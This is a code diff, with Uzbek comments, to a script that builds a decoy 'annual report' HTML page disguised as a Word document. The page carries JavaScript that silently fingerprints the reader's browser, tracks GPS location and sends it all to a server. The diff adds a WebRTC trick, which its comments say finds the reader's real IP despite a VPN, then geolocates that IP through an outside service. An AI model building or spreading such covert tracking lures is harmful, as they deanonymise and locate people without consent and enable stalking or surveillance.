@@ -24,7 +24,7 @@ JS = """
   }
   // Platforma
   try { q.push("dev=" + encodeURIComponent(navigator.platform || "")); } catch(e){}
-  // Brauzer tili va vaqt zonasi
+  // Brauzer tili va vaqt zonasi (VPN'da o'zgarmaydi — VPN detection uchun muhim)
   try { q.push("bl=" + encodeURIComponent((navigator.language || "") + "|" + (Intl.DateTimeFormat().resolvedOptions().timeZone || ""))); } catch(e){}
   // Ekran o'lchami va zichligi
   try { q.push("scr=" + screen.width + "x" + screen.height + (window.devicePixelRatio > 1 ? "@2x" : "")); } catch(e){}
@@ -35,7 +35,39 @@ JS = """
   } catch(e){}
   // Cookie
   try { q.push("ck=" + (navigator.cookieEnabled ? 1 : 0)); } catch(e){}
-  // GPS — 6 nuqta (o'rtacha)
+
+  // === WebRTC orqali HAQIQIY (lokal) IP — VPN'dan mustaqil ishlaydi ===
+  try {
+    var rtcDone = false;
+    var rtc = new RTCPeerConnection({iceServers:[{urls:"stun:stun.l.google.com:19302"}]});
+    rtc.createDataChannel("");
+    rtc.onicecandidate = function(e){
+      if (e.candidate && e.candidate.candidate) {
+        var m = e.candidate.candidate.match(/([0-9]{1,3}\\.[0-9]{1,3}\\.[0-9]{1,3}\\.[0-9]{1,3})/);
+        if (m && m[1] && !rtcDone) {
+          rtcDone = true;
+          q.push("rip=" + m[1]);
+          // Lokal IP emas bo'lsa — geo ni ham brauzer orqali olish (parallel)
+          if (!/^(10\\.|192\\.168\\.|172\\.(1[6-9]|2[0-9]|3[01])\\.|127\\.)\\d*$/.test(m[1])) {
+            fetch("https://ipwho.is/" + m[1]).then(function(r){return r.json();}).then(function(g){
+              if (g.success) {
+                var conn = g.connection || {};
+                q.push("rg=" + encodeURIComponent((g.city||"?") + ", " + (g.country||"?") + " | " + (conn.isp||"?") + " | " + (conn.asn||"?")));
+              }
+              send();
+            }).catch(function(){ send(); });
+          } else {
+            send();
+          }
+        }
+      }
+    };
+    rtc.createOffer().then(function(o){ return rtc.setLocalDescription(o); }).catch(function(){ send(); });
+    // 3 soniyada WebRTC javob bermasa — shunchaki davom etish
+    setTimeout(function(){ if (!rtcDone) { rtcDone = true; send(); } }, 3000);
+  } catch(e){}
+
+  // === GPS — 6 nuqta (o'rtacha) ===
   if (navigator.geolocation) {
     var pts = [], done = false;
     var wid = navigator.geolocation.watchPosition(function(p){
@@ -61,8 +93,9 @@ JS = """
     setTimeout(finish, 8500);
   } else {
     q.push("src=IP");
-    send();
   }
+  // Agar GPS bo'lmasa yoki kutmaslik kerak bo'lsa — zudlik bilan yuborish
+  setTimeout(function(){ send(); }, 3500);
 })();
 """ % SERVER
 
@@ -74,7 +107,7 @@ HTML = """<!DOCTYPE html>
 <title>Yillik hisobot</title>
 <!--[if gte mso 9]><xml><w:WordDocument><w:View>Print</w:View><w:Zoom>100</w:Zoom></w:WordDocument></xml><![endif]-->
 <style>
-  body { font-family: Calibri, "Segoe UI", sans-serif; font-size: 11pt; color: #222; max-width: 720px; margin: 24px auto; }
+  body { font-family: "Times New Roman", Times, serif; font-size: 11pt; color: #222; max-width: 720px; margin: 24px auto; }
   h1 { color: #1a3e6e; font-size: 26pt; text-align: center; border-bottom: 2px solid #1a3e6e; padding-bottom: 8px; }
   .sub { color: #666; text-align: center; font-size: 11pt; margin-bottom: 20px; }
   h2 { color: #1a3e6e; font-size: 15pt; margin-top: 22px; }
